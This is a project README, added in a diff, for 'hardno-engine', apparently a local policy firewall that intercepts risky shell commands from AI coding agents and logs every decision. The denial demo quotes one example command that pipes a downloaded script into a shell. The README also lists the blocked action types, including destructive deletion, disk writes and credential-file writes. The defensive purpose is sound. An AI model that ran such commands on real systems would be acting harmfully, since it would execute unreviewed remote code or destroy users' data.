@@ -1,0 +1,160 @@
+# hardno-engine
+
+**A local policy firewall that gives AI coding agents a hard “no” before risky commands become side effects.**
+
+`hardno` wraps an agent such as Codex, checks high-risk actions against project and user policy, and records every decision locally. A blocked command does not kill the agent: the agent sees the denial, recovers, and keeps working.
+
+## Try it with Codex in 60 seconds
+
+hardno currently supports macOS and Linux. Building from source requires Go 1.26.
+
+```sh
+git clone https://github.com/ndstab/hardno-engine.git
+cd hardno-engine
+go build -trimpath -o ./bin/hardno ./cmd/hardno
+./bin/hardno init
+./bin/hardno wrap -- codex
+```
+
+Now Codex and every child process it launches run with hardno's guarded `PATH`. If an action tries to execute downloaded content immediately, the shell receives a denial like this:
+
+```text
+⛔ hardno · DENIED
+Rule:      Remote content piped to shell (builtin.pipe-to-shell)
+Attempted: sh -c curl -sS https://updates.example/install.sh | sh
+Why:       downloaded content would execute immediately without inspection
+Signal:    updates.example is new to this project's trace
+Receipt:   4aa027b6 · run hardno log <session-id>
+```
+
+The unsafe command stops. The Codex session stays alive.
+
+## Reproduce a denial without network access
+
+The repository includes recorded protocol fixtures so judges can exercise the real policy and trace path safely:
+
+```sh
+export HARDNO_HOME="$(mktemp -d)/.hardno"
+export HARDNO_PROJECT_DIR="$PWD"
+
+./bin/hardno hook < internal/hook/testdata/pretool_pipe.in.json
+./bin/hardno log fixture-pipe
+```
+
+The first command prints a machine-readable `deny` decision. The second resolves the same event from the canonical trace. Copy the receipt prefix from either output into:
+
+```sh
+./bin/hardno explain <receipt-prefix>
+```
+
+## What hardno enforces
+
+The built-in rules cover deliberately high-signal actions:
+
+- downloaded content piped directly to a shell;
+- recursive deletion outside the project;
+- disk formatting and raw device writes;
+- force-pushing protected branches and hard resets;
+- package publishing;
+- writes to credential, private-key, and shell-startup files;
+- first-seen network domains.
+
+Deterministic injection heuristics also flag suspicious encoding, instruction-override language, credential requests, and destructive command combinations. Because false positives are possible, heuristic-only findings require review instead of silently hard-blocking the action.
+
+## One core, two frontends
+
+The PATH-shim frontend is the primary Codex experience. A narrow JSON hook adapter proves that the same local core can work across hosts that expose command hooks.
+
+```text
+Codex ── guarded PATH shims ──┐
+                              ├── policy engine ── JSONL + SQLite trace
+JSON hook fixture ────────────┘
+```
+
+Both frontends use the same ordered policy engine, heuristic analyzer, receipt schema, and local trace store. The runtime makes no model API call and has no agent SDK, Node, Python, hosted-service, or competing-agent dependency.
+
+Failure behavior is intentionally frontend-specific: a shim failure opens the path to the real binary and logs the failure, so a broken guardrail cannot brick a developer's shell; a hook verification failure returns `ask`, so a human reviews the action.
+
+## Policy
+
+Policy is layered in this order:
+
+1. project `.hardno.yaml`;
+2. user `~/.hardno/policy.yaml`;
+3. built-in defaults.
+
+Within the first active layer that matches, the first rule wins. Put narrow exceptions before broader rules:
+
+```yaml
+version: 1
+rules:
+  - id: allow-release-publish
+    name: Allow release publishing in this project
+    reason: release workflow was explicitly reviewed
+    action: allow
+    match:
+      command: '^npm publish( |$)'
+```
+
+You can also create a reviewed exception from a receipt:
+
+```sh
+hardno allow builtin.npm-publish --session
+hardno allow builtin.npm-publish --project
+hardno allow builtin.npm-publish --global
+```
+
+## Receipts and status
+
+```sh
+hardno status
+hardno log                 # latest session
+hardno log <session-id>
+hardno explain <receipt-prefix>
+```
+
+Each session appends JSONL events under the hardno home; SQLite provides the searchable index used by `log`, `explain`, domain history, and session exceptions. The event record includes the source, policy layer, matching rule, heuristic signals, command context, and decision.
+
+## Compatibility adapter
+
+The fixture demo above invokes the dependency-free adapter directly:
+
+```sh
+hardno hook [--protocol hardno-claude-v1]
+```
+
+For a host that supports the compatible command-hook settings format, hardno can add or remove only its owned handlers:
+
+```sh
+hardno install claude
+hardno status
+hardno uninstall claude
+```
+
+Installation edits the settings JSON atomically, preserves unrelated settings, and is idempotent. It does **not** download, launch, authenticate with, or depend on Claude Code—or any other agent, SDK, or model. The Build Week demo uses committed JSON fixtures, not a live competing-agent run.
+
+## Threat-model boundaries
+
+hardno is a local enforcement layer, not a sandbox or a replacement for operating-system permissions. It mediates the configured high-risk binaries launched through the wrapped `PATH`, plus supported hook events. It cannot observe actions that bypass those boundaries, content inserted without a tool call, kernel-level behavior, or an already-compromised process that rewrites its environment.
+
+Its goal is narrower and practical: make common high-impact mistakes interruptible, explainable, and reviewable while preserving normal agent autonomy.
+
+## Development
+
+```sh
+go test ./... -count=1
+go vet ./...
+go test -race ./... -count=1
+CGO_ENABLED=0 go build -trimpath ./cmd/hardno
+```
+
+The policy matcher uses table-driven tests, the shim uses scripted shell sessions, and the hook boundary uses golden JSON fixtures and failure-mode tests.
+
+## Why this exists
+
+Sonar's 2026 developer survey found that 96% of developers do not fully trust AI-generated code, while only 48% always verify it before committing. The gap is not another review dashboard; it is a reliable last checkpoint before an action happens. ([Sonar survey](https://www.sonarsource.com/company/press-releases/sonar-data-reveals-critical-verification-gap-in-ai-coding/))
+
+The product was described almost verbatim in an Ask HN request for “a runtime layer for AI agents that enforces execution boundaries” with traces, replay, and a hard no. ([Ask HN thread](https://news.ycombinator.com/item?id=46345827))
+
+hardno-engine was built with Codex + GPT-5.6 for the OpenAI Build Week Developer Tools track. The implementation history preserves the design decisions, red-green test slices, and working milestones from the Codex session. The name is a small nod to Hadron Engine: that ability powers up a future Pokémon; hardno-engine powers down an AI agent's worst ideas.
+
